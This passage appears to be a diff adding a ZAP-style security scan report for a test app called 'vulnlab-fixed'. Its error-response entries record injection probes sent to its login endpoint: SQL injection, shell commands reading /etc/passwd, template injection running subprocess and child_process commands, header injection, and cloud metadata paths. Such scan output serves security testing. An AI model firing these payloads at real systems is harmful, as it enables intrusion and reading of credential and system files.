+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\u0026cat \/etc\/passwd\u0026\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "333",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\u0026type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "207",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe' AND '1'='1\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "197",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe' AND '1'='1' -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "220",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe' UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "148",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "323",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe'\u0026cat \/etc\/passwd\u0026'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "353",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe'\u0026type %SYSTEMROOT%\\\\win.ini\u0026'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "174",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe'(\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "238",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe') UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "325",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe';cat \/etc\/passwd;'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "385",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe';get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "359",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe'|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "231",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe) UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "163",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe;\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "314",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe;cat \/etc\/passwd;\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "388",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe;get-help #\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "372",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe;get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "210",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\" AND \\\"1\\\"=\\\"1\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "202",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\" AND \\\"1\\\"=\\\"1\\\" -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "225",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\" UNION ALL select NULL -- \")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "155",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "315",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\"\u0026cat \/etc\/passwd\u0026\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "341",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\"\u0026type %SYSTEMROOT%\\\\win.ini\u0026\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "321",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\";cat \/etc\/passwd;\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "376",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\";get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "345",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe\\\"|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "337",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"John Doe|type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "675",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"Set-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "85",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"URL='http:\/\/4952448891640237783.owasp.org'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "151",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "407",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\"'\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "280",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\"+response.write(196,700*7,324)+\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "762",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\"\/><xsl:value-of select=\\\"system-property('xsl:vendor')\\\"\/><!--\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "257",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var=\\\"\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "129",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\"><!--#EXEC cmd=\\\"dir \\\\\\\"--><\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "124",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"\\\"><!--#EXEC cmd=\\\"ls \/\\\"--><\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "415",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"]]>\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "691",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"any?\\nSet-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "683",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"any?\\r\\nSet-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "702",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"any?\\r\\nSet-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\\r\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "687",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"any\\nSet-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "679",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"any\\r\\nSet-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "692",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"any\\r\\nSet-cookie: Tamper=6ed87315-3c93-400f-8118-06ab8beb61ca\\r\\n\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "307",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"cat \/etc\/passwd\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "365",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"get-help\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "106",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"http:\/\/\\\\4952448891640237783.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "25",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"http:\/\/www.google.com\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "17",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"http:\/\/www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "31",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"http:\/\/www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "19",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"http:\/\/www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "38",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"http:\/\/www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "78",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"https:\/\/4952448891640237783%2eowasp%2eorg\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "71",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"https:\/\/4952448891640237783.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "91",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"https:\/\/4952448891640237783.owasp.org\/?John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "100",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"https:\/\/\\\\4952448891640237783.owasp.org\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "295",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"response.write(196,700*7,324)\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "758",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"system-property('xsl:vendor')\/>\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "328",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "53",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"www.google.com\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "41",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "61",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "48",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "63",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "433",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj 7835*2328 zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "473",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj#set($x=9708*9665)${x}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "453",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj#{3822*9761}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "445",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj${2193*3874}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "467",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj<%=7126*7645%>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "478",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj<p th:text=\\\"${3341*8365}\\\"><\/p>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "456",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{#5694*2886}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "442",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{1462*9460}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "460",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{@5343*1731}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "486",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{@math key=\\\"3305\\\" method=\\\"multiply\\\" operand=\\\"7783\\\"\/}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "461",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{{5711*7013}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "499",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{{76950|add:74440}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "464",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{{=5291*6409}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "508",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"zj{{print \\\"7969\\\" \\\"5199\\\"}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "587",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"{system(\\\"sleep 15\\\")}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "529",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"{{= global.process.mainModule.require('child_process').execSync('sleep 15').toString() }}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "562",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"{{\\\"\\\".__class__.__mro__[1].__subclasses__()[157].__repr__.__globals__.get(\\\"__builtins__\\\").get(\\\"__import__\\\")(\\\"subprocess\\\").check_output(\\\"sleep 15\\\")}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "572",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"{{__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "551",
+							"uri": "http://vulnlab-fixed:8080/api/login",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login ()(\"{{range.constructor(\\\"return eval(\\\\\\\"global.process.mainModule.require('child_process').execSync('sleep 15').toString()\\\\\\\")\\\")()}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "595",
+							"uri": "http://vulnlab-fixed:8080/api/login/",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/login\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "439",
+							"uri": "http://vulnlab-fixed:8080/computeMetadata/v1/",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/computeMetadata\/v1\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "432",
+							"uri": "http://vulnlab-fixed:8080/latest/meta-data/",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/latest\/meta-data\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "502",
+							"uri": "http://vulnlab-fixed:8080/metadata/instance",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/metadata\/instance ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "504",
+							"uri": "http://vulnlab-fixed:8080/metadata/v1",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/metadata\/v1 ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "452",
+							"uri": "http://vulnlab-fixed:8080/opc/v1/instance/",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/opc\/v1\/instance\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "471",
+							"uri": "http://vulnlab-fixed:8080/opc/v2/instance/",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/opc\/v2\/instance\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "513",
+							"uri": "http://vulnlab-fixed:8080/openstack/latest/meta_data.json",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/openstack\/latest\/meta_data.json ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						},
+						{
+							"id": "597",
+							"uri": "http://vulnlab-fixed:8080/api/profile/",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/profile\/ ()(\"John Doe\")",
+							"method": "PUT",
+							"param": "",
+							"attack": "",
+							"evidence": "500",
+							"otherinfo": ""
+						}
+					],
+					"count": "259",
+					"systemic": false,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "388",
+					"wascid": "20",
+					"sourceid": "26"
+				},
+				{
+					"pluginid": "90022",
+					"alertRef": "90022",
+					"alert": "Application Error Disclosure",
+					"name": "Application Error Disclosure",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>This page contains an error/warning message that may disclose sensitive information like the location of the file that produced the unhandled exception. This information can be used to launch further attacks against the web application. The alert could be a false positive if the error message is found inside a documentation page.</p>",
+					"instances":[ 
+						{
+							"id": "625",
+							"uri": "http://vulnlab-fixed:8080/api/comments",
+							"nodeName": "http:\/\/vulnlab-fixed:8080\/api\/comments ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "HTTP/1.1 500",
+							"otherinfo": ""
+						},
+						{
+							"id": "656",
+							"uri": "http://vulnlab-fixed:8080/api/login",
